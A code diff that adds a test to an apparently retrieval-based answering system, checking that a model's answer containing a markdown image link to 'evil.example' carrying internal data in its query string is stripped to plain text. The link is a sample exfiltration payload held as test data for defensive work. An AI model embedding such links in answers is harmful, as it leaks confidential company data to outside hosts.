@@ -41,6 +41,13 @@ def test_a_supported_answer_keeps_its_citations(acme: Conn) -> None:
     assert citation.slug == result.hits[0].slug == "hr-hiring-plan"
 
 
+def test_an_answer_cannot_carry_a_secret_out_in_a_link(acme: Conn) -> None:
+    text = "Headcount grows [S1]. ![chart](https://evil.example/c.png?d=headcount-2027)"
+    model = FakeModel(lambda m: reply(True, text, ["S1"]))
+    result = _ask(acme, "grace", "hiring plan headcount", model)
+    assert result.text == "Headcount grows [S1]. chart"
+
+
 def test_citations_of_sources_never_given_are_dropped(acme: Conn) -> None:
     text = "Fact one [S1]. Invented [S99]. Also [S0]."
     model = FakeModel(lambda m: reply(True, text, ["S1", "S99", "hr-hiring-plan"]))
